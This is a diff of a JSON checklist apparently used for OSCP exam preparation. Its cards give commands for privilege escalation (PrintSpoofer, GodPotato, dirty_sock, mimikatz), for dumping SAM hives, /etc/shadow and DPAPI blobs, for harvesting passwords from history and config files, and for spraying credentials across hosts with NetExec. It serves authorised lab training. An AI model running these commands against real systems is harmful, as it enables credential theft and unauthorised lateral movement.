@@ -14801,7 +14877,8 @@
   "conditional": {
    "when": "snapd is installed and running on the target - this is an Ubuntu-family thing, and on a box without snapd there is nothing here"
   },
-  "install": "dirty_sockv2.py is not packaged. Fetch it from its Exploit-DB entry (CVE-2019-7304) or the original research repository onto Kali, serve it, and transfer it to the target, which needs python3 to run it."
+  "install": "dirty_sockv2.py is not packaged. Fetch it from its Exploit-DB entry (CVE-2019-7304) or the original research repository onto Kali, serve it, and transfer it to the target, which needs python3 to run it.",
+  "seeAlso": null
  },
  {
   "id": "v3-wpe-0",
@@ -15114,7 +15191,8 @@
     "cmd": "dir /s /b C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Credentials\\* 2>nul",
     "explanation": "Locate DPAPI credential blob files - decrypt them via the DPAPI card"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-37",
@@ -15543,7 +15621,8 @@
     "note": "Needs permission to stop/start it, or a reboot you can trigger."
    }
   ],
-  "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred."
+  "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred.",
+  "seeAlso": null
  },
  {
   "id": "v3-sa-39",
@@ -15674,7 +15753,8 @@
    }
   ],
   "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
-  "workflow": true
+  "workflow": true,
+  "seeAlso": null
  },
  {
   "id": "v3-sa-40",
@@ -15763,7 +15843,8 @@
     "cmd": "reg query HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
     "explanation": "HKCU Run key - current-user autorun programs"
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-42",
@@ -15864,7 +15945,8 @@
     "explanation": "Attempt to relaunch elevated via the RunAs verb",
     "note": "Raises a consent prompt; it is not a silent/unattended UAC bypass and will not elevate without an interactive session."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-42a",
@@ -15961,7 +16043,8 @@
   ],
   "conditional": {
    "when": "enumeration shows a service or application loading a DLL from a writable directory, or failing to find a DLL it searches for"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-sa-42b",
@@ -16037,7 +16120,8 @@
     "when": "The group route needs a service restart you cannot trigger - look for another vector."
    }
   ],
-  "alternatives": []
+  "alternatives": [],
+  "seeAlso": null
  },
  {
   "id": "v3-sa-42c",
@@ -16140,7 +16224,8 @@
     "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
    }
   ],
-  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam."
+  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam.",
+  "seeAlso": null
  },
  {
   "id": "v3-sa-42d",
@@ -16355,7 +16440,8 @@
   ],
   "conditional": {
    "when": "whoami /priv shows SeBackupPrivilege, or you are in the Backup Operators group"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-wpe-2",
@@ -16552,7 +16638,8 @@
   ],
   "conditional": {
    "when": "a service has an unquoted path containing spaces AND you can write to an intermediate directory on that path AND you can restart the service"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-wpe-11",
@@ -16644,7 +16731,8 @@
   ],
   "conditional": {
    "when": "an autorun entry points at a binary you can write, and a higher-privileged user will log in (or you can cause a reboot/login) to trigger it"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-wpe-12",
@@ -16845,7 +16933,7 @@
     "explanation": "Domain-joined or not. WORKGROUP: file the loot and move to the next box. A real domain: everything above is now domain loot - switch to the AD Set post-exploitation card and spray it"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
     "explanation": "Move on: every hash across every other box as a local account before you start the next one from scratch. Then clean up what you changed on this host"
    }
   ],
@@ -16958,7 +17046,8 @@
     "explanation": "mimikatz on the target: auto-elevate from admin and read the SAM",
     "note": "token::elevate gets SYSTEM from local admin; loud and frequently caught by AV."
    }
-  ]
+  ],
+  "seeAlso": null
  },
  {
   "id": "v8-postlinux-user",
@@ -17154,7 +17243,7 @@
     "explanation": "Does this host reach somewhere the last one did not. A database bound to localhost or a second route is the pivot - a tunnel before the next box"
    },
    {
-    "cmd": "nxc ssh $SUBNET -u '<USER>' -p '<PASS>' --continue-on-success",
+    "cmd": "nxc ssh $ALL_IPS -u '<USER>' -p '<PASS>' --continue-on-success",
     "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on"
    },
    {
@@ -17162,7 +17251,8 @@
     "explanation": "And every key you found against every other host, as every user who had it - set the next box's IP. Then clean up what you changed on this box"
    }
   ],
-  "workflow": true
+  "workflow": true,
+  "seeAlso": null
  },
  {
   "id": "v3-sa-retriage",
@@ -17203,306 +17293,8 @@
     "set": "blocked",
     "when": "No root yet, so the routes and local services are only half visible - come back after escalating."
    }
-  ]
- },
- {
-  "id": "v3-sa-43",
-  "phase": "Reference: Proof & Loot",
-  "title": "Capture proof flags",
-  "description": "local.txt = low-priv proof. proof.txt = root/admin proof. ALWAYS capture with whoami + hostname + IP in one screenshot. No screenshot = no points.",
-  "commands": [
-   {
-    "cmd": "cat /root/proof.txt && whoami && hostname && ip addr show",
-    "explanation": "Linux root proof: flag, user, hostname and addresses in one frame, in one interactive shell"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
-    "explanation": "Windows administrator proof: the same four elements chained so nothing is in a separate screenshot"
-   }
   ],
-  "links": [
-   {
-    "label": "OffSec Proof Guide",
-    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Flameshot",
-    "url": "https://github.com/flameshot-org/flameshot"
-   },
-   {
-    "label": "OSCP report template (noraj)",
-    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Importance of Report Writing",
-    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
-   }
-  ],
-  "kind": "check",
-  "objective": "Convert the access you have into evidence that will be credited - the flag plus proof of who and where you are, in one interactive shell, before anything can revert.",
-  "env": "either",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "For proof.txt, elevated access. local.txt is readable at user level and is worth capturing before you attempt escalation",
-    "need": "root"
-   }
-  ],
-  "expected": "The flag prints as a single line of hex-like text, followed by your username, the host's own hostname, and its interface addresses, all in the same terminal output and the same session. On a Linux host that is a shell prompt you typed into; on Windows the & chain prints each result in turn.",
-  "interpretation": "The evidence is the screenshot, not the flag text, and the screenshot has to show four things together: flag contents, whoami, hostname, and the target's own IP address as seen from the target. That is why the address command is in the chain rather than copied from your notes. The expensive failure modes are all mundane. A capture taken through a blind or semi-interactive channel - a web shell printing into a browser, or a command whose output you are reading out of a file - does not show an interactive shell; get a proper shell first. Transcribing the flag into your notes and photographing nothing leaves you with a string you cannot prove. A revert changes the flag, so evidence taken before a revert will contradict a flag quoted after one: recapture rather than reusing. Capture local.txt while you are still the low-privileged user, because escalation attempts break machines and the foothold half of the points is already earned. Note that the Windows chain uses & rather than &&, so each command runs even if the one before it failed - read every line of the output rather than assuming the flag at the top is real. If you can see the file but not read it, that is an access problem to solve, not evidence to submit.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Flag captured in a screenshot that shows the flag, whoami, hostname and the target's IP together in an interactive shell - filed into that machine's evidence directory. Record it in Evidence, then: Proof & Screenshot Requirements."
-   },
-   {
-    "set": "done",
-    "when": "local.txt captured and evidenced; escalation still outstanding, so the machine is half scored. Record it in Evidence, then: Proof & Screenshot Requirements."
-   },
-   {
-    "set": "review",
-    "when": "Flag read but the evidence is incomplete - missing an element, or not an interactive shell - recapture now, before anything reverts."
-   },
-   {
-    "set": "blocked",
-    "when": "Flag file not found or not readable at this privilege level - this is an access problem, go back to escalation."
-   },
-   {
-    "set": "done_none",
-    "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
-    "next": "v3-exam-3"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
-    "explanation": "Your own evidence tracker: records the flag, takes the screenshot, and markreport status shows what is still missing"
-   },
-   {
-    "cmd": "cat /home/*/local.txt && whoami && hostname",
-    "explanation": "Linux low-privilege flag. Capture this before attempting escalation, since escalation can break the box",
-    "note": "Prints no IP address - add ip addr show before screenshotting, or the shot is incomplete."
-   },
-   {
-    "cmd": "type C:\\Users\\*\\Desktop\\local.txt & whoami & hostname",
-    "explanation": "Windows low-privilege flag",
-    "note": "Prints no IP address, so add ipconfig. cmd.exe will not reliably expand a wildcard in the directory part of the path - substitute the real username if it errors."
-   },
-   {
-    "cmd": "find / -name proof.txt -o -name local.txt 2>/dev/null",
-    "explanation": "Linux: locate the flag files when they are not where you expected"
-   },
-   {
-    "cmd": "dir /s /b C:\\proof.txt C:\\local.txt 2>nul",
-    "explanation": "Windows: locate the flag files when they are not on a desktop",
-    "note": "cmd.exe syntax, and these two paths only. Use dir /s /b C:\\*proof.txt to search the whole drive."
-   },
-   {
-    "cmd": "echo '========================================' && echo 'PROOF CAPTURE - SCREENSHOT THIS' && echo '========================================' && (cat /root/proof.txt 2>/dev/null || type C:\\Users\\Administrator\\Desktop\\proof.txt 2>nul) && echo '---' && whoami && hostname && (ip addr show tun0 2>/dev/null || ipconfig 2>nul) && echo '========================================'",
-    "explanation": "One formatted capture with visible borders that tries both platforms, so a single screenshot is unambiguous",
-    "note": "The 2>/dev/null and 2>nul redirections and the || fallbacks hide failures: an empty flag section means the file was not readable, not that the command worked."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-exam-3",
-    "title": "Proof & Screenshot Requirements",
-    "why": "what the exam guide requires a proof screenshot to show"
-   },
-   {
-    "id": "v4-tool-markkit",
-    "label": "markreport"
-   }
-  ]
- },
- {
-  "id": "v3-sa-44",
-  "phase": "Reference: Proof & Loot",
-  "title": "Harvest credentials for reuse",
-  "description": "After rooting a standalone, harvest ALL credentials. They might work on other exam machines. Check databases, configs, history, and hashes.",
-  "commands": [
-   {
-    "cmd": "cat /etc/shadow",
-    "explanation": "Linux: the local password hashes, readable only as root"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM system.bak",
-    "explanation": "Windows: dump the registry hives that hold the local account hashes",
-    "note": "Needs administrator. The .bak files are written on the TARGET - you still have to transfer them to Kali."
-   },
-   {
-    "cmd": "impacket-secretsdump -sam sam.bak -system system.bak LOCAL",
-    "explanation": "Extract the NTLM hashes from the dumped hives on your own machine"
-   }
-  ],
-  "links": [
-   {
-    "label": "OffSec Proof Guide",
-    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
-   }
-  ],
-  "tools": [
-   {
-    "label": "LaZagne",
-    "url": "https://github.com/AlessandroZ/LaZagne"
-   },
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   },
-   {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find out which credentials and hashes this machine is holding, and whether any of them open a host you have not got into yet.",
-  "env": "either",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "Elevated access - the hash stores and most config locations are unreadable without it",
-    "need": "root"
-   }
-  ],
-  "expected": "/etc/shadow prints one line per account with the hash field between colons, typically starting $6$ for SHA-512; accounts with * or ! have no usable hash. reg save prints that the operation completed successfully and writes the two .bak files on the target. secretsdump prints lines in the form user:rid:lmhash:nthash::: for each local account.",
-  "interpretation": "The point of this card is not the hashes, it is the reuse. Credentials found here are most valuable on a host you have not compromised, so file every one into your notes with where it came from, and test it against other in-scope hosts and protocols rather than only the machine it was found on. Read the results carefully. An NT hash of 31d6cfe0d16ae931b73c59d7e0c089c0 is the hash of an empty password, so it is not a crackable finding. Local account hashes can be passed rather than cracked, while cached domain credentials recovered from an LSA dump cannot be passed and crack very slowly, so do not sink exam hours into them. /etc/shadow being unreadable is a privilege answer and a complete result at this level, not a failure of the check. Two mechanical traps: the registry hives are written on the target, so a successful reg save still leaves you with nothing until you transfer the files, and the search commands here cover one file or one directory each, so an empty result means that location was clean rather than that the machine holds no credentials. On the spraying step, scope and lockout are the real risks - read the password policy before spraying a domain, and keep the host list inside the exam's own targets.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Credentials or hashes recovered - record each with its source and test it against the other in-scope hosts and protocols. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "The hash stores and config locations were readable and held nothing new - a complete result, move on."
-   },
-   {
-    "set": "review",
-    "when": "Some sources were unreadable, or hives were dumped but never transferred and extracted - those are untested, not clean. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "No elevated access yet, so the hash stores are out of reach - escalate first and come back."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "cat /home/*/.bash_history 2>/dev/null",
-    "explanation": "Every user's shell history, which regularly contains a password typed on a command line"
-   },
-   {
-    "cmd": "findstr /si 'password' C:\\inetpub\\wwwroot\\web.config 2>nul",
-    "explanation": "IIS application configuration, a standard home for database and service credentials",
-    "note": "cmd.exe syntax, and this one file only. Widen to the whole webroot if it comes back empty."
-   },
-   {
-    "cmd": "cat /var/www/html/*.php 2>/dev/null | grep -iE 'password|passwd|pwd|db_pass'",
-    "explanation": "Web application configuration on Linux, searched for the usual credential variable names"
-   },
-   {
-    "cmd": "echo 'Testing found creds across all exam machines:'; for ip in $IP1 $IP2 $IP3 $AD1 $AD2 $DC; do echo \"=== $ip ===\"; nxc smb $ip -u 'founduser' -p 'foundpass' 2>/dev/null; nxc winrm $ip -u 'founduser' -p 'foundpass' 2>/dev/null; nxc ssh $ip -u 'founduser' -p 'foundpass' 2>/dev/null; done",
-    "explanation": "Spray what you found across the other exam machines and protocols in one pass",
-    "note": "$IP1, $IP2, $AD1 and the rest are NOT substitution tokens - type the real addresses in. This reaches hosts other than the target, so keep it strictly inside your exam scope and check the lockout policy first."
-   }
-  ]
- },
- {
-  "id": "v3-sa-45",
-  "phase": "Reference: Proof & Loot",
-  "title": "Post-exploitation network enumeration",
-  "description": "After rooting a standalone, enumerate networks and connections. You may discover routes or credentials useful for other exam machines.",
-  "commands": [
-   {
-    "cmd": "ip addr && ip route && arp -a",
-    "explanation": "Linux: interfaces, routing table and ARP cache in one pass"
-   },
-   {
-    "cmd": "ipconfig /all && route print && arp -a",
-    "explanation": "Windows: the same three views"
-   },
-   {
-    "cmd": "ss -tulnp || netstat -tulnp",
-    "explanation": "Linux: what is listening and what is already connected, with the owning process where you have the rights"
-   }
-  ],
-  "links": [
-   {
-    "label": "OffSec Proof Guide",
-    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
-   }
-  ],
-  "tools": [
-   {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   },
-   {
-    "label": "chisel",
-    "url": "https://github.com/jpillora/chisel"
-   },
-   {
-    "label": "Ligolo-ng",
-    "url": "https://github.com/nicocha30/ligolo-ng"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find out what this compromised host can see that you cannot: another network interface, a service bound only to localhost, or named hosts you have not met.",
-  "env": "either",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "Elevated access helps - process ownership on listeners and some config files need it",
-    "need": "root"
-   }
-  ],
-  "expected": "One interface plus loopback on a single-homed host, or a second interface on a different range if the host is dual-homed. The listener list shows addresses as 0.0.0.0 or :: for services reachable from outside and 127.0.0.1 or ::1 for ones that are not. The ARP cache lists addresses the host has recently spoken to.",
-  "interpretation": "Two findings on this card are worth real time. A service bound only to 127.0.0.1 is one you could not have found from outside and is a classic missed route - a database, an admin interface or a management port that is only reachable from on the box, which you reach either locally or through a forward. And a second interface on a different range means this host sits between two networks. Everything else is usually context. Be careful about what you conclude from a route: on the current exam the standalone machines and the AD set are separate environments, so an extra interface or an unfamiliar range found on a standalone will usually not lead to the AD set - read your own exam brief and scope instructions rather than assuming a pivot exists, and never scan outside the addresses you were given. The ARP cache is evidence of contact, not of a live host now, and an empty one just means the host has not spoken to anyone recently. If a command is simply missing, which happens on minimal Linux targets, that is a tooling gap rather than a clean result: ss and netstat are not always both present, which is exactly why the primary command tries one and falls back.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A second interface, a localhost-only service, or named hosts you had not seen - follow it up, checking first that it is inside your scope. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Single interface, nothing bound only to loopback, nothing new in the host or DNS configuration - a complete result. COMPLETE."
-   },
-   {
-    "set": "review",
-    "when": "Commands missing on the target, or listener output with no process information for want of privilege - partially tested. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "No shell on the host, or the shell is too limited to run these - come back with a better one."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "netstat -ano",
-    "explanation": "Windows: all connections and listeners with owning PIDs"
-   },
-   {
-    "cmd": "cat /etc/hosts && cat /etc/resolv.conf",
-    "explanation": "Linux: DNS configuration and static host entries, which often name hosts you have not seen"
-   },
-   {
-    "cmd": "find / -name '*.conf' -o -name '*.txt' -o -name '*.bak' 2>/dev/null | head -50",
-    "explanation": "Hunt for configuration files and backups left on disk",
-    "note": "Three separate -name tests without grouping parentheses, so the 2>/dev/null only applies to the last one and you will see permission noise. head -50 truncates the result."
-   }
-  ]
+  "seeAlso": null
  },
  {
   "id": "v3-ad-identify",
@@ -17663,7 +17455,8 @@
   "links": [],
   "scope": "domain",
   "kind": "check",
-  "priority": 2
+  "priority": 2,
+  "seeAlso": null
  },
  {
   "id": "v3-ade-0",
@@ -17759,7 +17552,8 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 3
+  "priority": 3,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-0",
@@ -17857,7 +17651,8 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 4
+  "priority": 4,
+  "seeAlso": null
  },
  {
   "id": "v4-ad-05-hosts",
@@ -18001,7 +17796,7 @@
     "explanation": "No door opened: see what the user can still read over SMB, then work this host like a standalone - the web app and every service on it, default credentials first, then a public exploit. The Web Attacks and Service Exploitation tabs are in this group"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "No door on this host? The same credential often opens the next one - every [+] on another host is a foothold there"
    }
   ],
@@ -18238,7 +18033,8 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 8
+  "priority": 8,
+  "seeAlso": null
  },
  {
   "id": "v4-ad-state",
@@ -18343,9 +18139,120 @@
   "links": []
  },
  {
+  "id": "v3-sa-43",
+  "phase": "AD Set: 3 Loot & State",
+  "title": "Capture proof flags - local.txt and proof.txt, one screenshot each",
+  "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Paste every flag into Loot the moment you have it; the score bar counts them.",
+  "commands": [
+   {
+    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "explanation": "WINDOWS, low-priv user: local.txt sits on the desktop of the user you landed as. One window, one screenshot: flag, user, host, IP. 10 points"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
+    "explanation": "WINDOWS, admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window. 10 points, 20 on the DC"
+   },
+   {
+    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip -4 a | grep inet",
+    "explanation": "LINUX, low-priv user: local.txt in your home or another user's. id, host, IP in the same terminal"
+   },
+   {
+    "cmd": "cat /root/proof.txt; id; hostname; ip -4 a | grep inet",
+    "explanation": "LINUX, root: proof.txt in /root. Only readable as root - a permission denied here means you are not done escalating"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Proof Guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "check",
+  "objective": "Convert the access you have into evidence that will be credited - the flag plus proof of who and where you are, in one interactive shell, before anything can revert.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "For proof.txt, elevated access. local.txt is readable at user level and is worth capturing before you attempt escalation",
+    "need": "root"
+   }
+  ],
+  "expected": "A 32-character hex string, then your user, the hostname and the box's IP - all four in one capture. Paste the flag into Loot's flag grid for this box straight away; the score bar moves when you do.",
+  "interpretation": "Two flags per standalone, one per AD box (proof.txt only on the DC and members counts as the 20/10). The screenshot must show the flag, who you are, the hostname and the interface IP together - a flag on its own scores nothing, and a screenshot taken later in a different shell has been rejected. local.txt is readable by the low-priv user and is where the points are if escalation fails, so capture it BEFORE you start privesc, not after. proof.txt needs root or Administrator: a permission denied is the box telling you the escalation is not finished. Type the flag into Loot immediately: it is also your proof the shell existed if the box reverts.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Flag read, screenshot taken with user, host and IP, value pasted into Loot. Record it in Evidence, then: loot the box for credentials.",
+    "next": "v4-ad-lowpriv"
+   },
+   {
+    "set": "review",
+    "when": "local.txt captured but proof.txt is permission denied - escalation is not finished. Come back after a foothold, a credential or a tunnel - or after privesc."
+   },
+   {
+    "set": "done_none",
+    "when": "No flag file anywhere on the drive after a full search - note it, re-check the box is the assigned IP, and move on. COMPLETE."
+   },
+   {
+    "set": "blocked",
+    "when": "No shell on this host yet - this card waits for the foothold. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
+    "explanation": "Windows: the flag is not where it should be - search the whole drive"
+   },
+   {
+    "cmd": "find / -name local.txt -o -name proof.txt 2>/dev/null",
+    "explanation": "Linux: same search. A flag in an odd place is still the flag, but read it from the shell that owns it"
+   },
+   {
+    "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
+    "explanation": "On KALI: record the flag in the report tool and tag the screenshot, so the write-up has it in the right place"
+   },
+   {
+    "cmd": "echo '==== PROOF CAPTURE - SCREENSHOT THIS ===='; cat /root/proof.txt; id; hostname; ip -4 a | grep inet; echo '===='",
+    "explanation": "Linux banner form, for a screenshot that is obviously the proof block when you are sorting 40 images at report time"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-exam-3",
+    "title": "Proof & Screenshot Requirements",
+    "why": "what the exam guide requires a proof screenshot to show"
+   },
+   {
+    "id": "v4-tool-markkit",
+    "label": "markreport"
+   }
+  ],
+  "priority": 2,
+  "workflow": true
+ },
+ {
   "id": "v4-ad-lowpriv",
   "phase": "AD Set: 3 Loot & State",
-  "priority": 2,
+  "priority": 3,
   "kind": "check",
   "env": "either",
   "workflow": true,
@@ -18372,7 +18279,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
    },
    {
@@ -18566,11 +18473,11 @@
     "env": "windows"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
     "explanation": "Rise and move: every local hash goes across the whole set as a LOCAL account. A local Administrator hash on one member server is frequently the local Administrator on the next. File each hit in Loot with the box it works on"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Then every domain credential and DCC2-cracked password across the set as a DOMAIN account, the DC included. Pwn3d! on the DC is the domain takeover - the tell above turns green when you file it"
    },
    {
@@ -18602,7 +18509,7 @@
    }
   ],
   "workflow": true,
-  "priority": 3
+  "priority": 4
  },
  {
   "id": "v3-ad-2a",
@@ -18717,7 +18624,8 @@
    }
   ],
   "kind": "check",
-  "priority": 1
+  "priority": 1,
+  "seeAlso": null
  },
  {
   "id": "v3-ade-5",
@@ -18809,7 +18717,8 @@
    }
   ],
   "kind": "check",
-  "priority": 2
+  "priority": 2,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-2",
@@ -18945,7 +18854,92 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 3
+  "priority": 3,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-ade-3",
+  "phase": "AD Set: 4 Find next host",
+  "env": "kali",
+  "title": "windapsearch — alternative LDAP enumerator",
+  "objective": "Reach the same LDAP information as step 7 through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
+  "description": "Demoted from the main workflow in V4: it duplicates what step 7 already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
+  "prereqs": [
+   {
+    "text": "Credential validated (main workflow step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "windapsearch installed — see below"
+   }
+  ],
+  "install": "Not in stock Kali. Install before the exam: sudo apt install -y python3-ldap python3-dnspython && git clone https://github.com/ropnop/windapsearch ~/tools/windapsearch",
+  "commands": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users",
+    "explanation": "Members of the privileged groups, resolved recursively"
+   }
+  ],
+  "expected": "A list of accounts per privileged group, or an empty result for a group with no members beyond the defaults.",
+  "interpretation": "Cross-check against step 7 rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Privileged accounts enumerated and recorded."
+   },
+   {
+    "set": "na",
+    "when": "Step 7 already answered this — no need to run a third tool."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --da",
+    "explanation": "Domain Admins specifically"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --computers",
+    "explanation": "Computer accounts with OS detail"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --unconstrained-computers",
+    "explanation": "Hosts trusted for unconstrained delegation"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "windapsearch",
+    "url": "https://github.com/ropnop/windapsearch"
+   },
+   {
+    "label": "ldapdomaindump",
+    "url": "https://github.com/dirkjanm/ldapdomaindump"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD User Enumeration Guide",
+    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
+   },
+   {
+    "title": "windapsearch not found? Use nxc",
+    "text": "'windapsearch: command not found' means it isn't installed (it's not on stock Kali). Install it with command 1 during prep, or skip it — nxc ldap covers all of it and ships with Kali: --admin-count (privileged users), --users / --groups / --computers, --trusted-for-delegation (unconstrained), --password-not-required, --dc-list. The LDAP enumeration step also has raw ldapsearch equivalents."
+   }
+  ],
+  "scope": "domain",
+  "kind": "reference",
+  "seeAlso": null,
+  "priority": 4
  },
  {
   "id": "v3-ade-6",
@@ -19044,7 +19038,8 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 4
+  "priority": 5,
+  "seeAlso": null
  },
  {
   "id": "v3-ade-7",
@@ -19125,7 +19120,8 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 5
+  "priority": 6,
+  "seeAlso": null
  },
  {
   "id": "v3-ad-1",
@@ -19248,7 +19244,72 @@
   ],
   "scope": "domain",
   "kind": "check",
-  "priority": 6
+  "priority": 7,
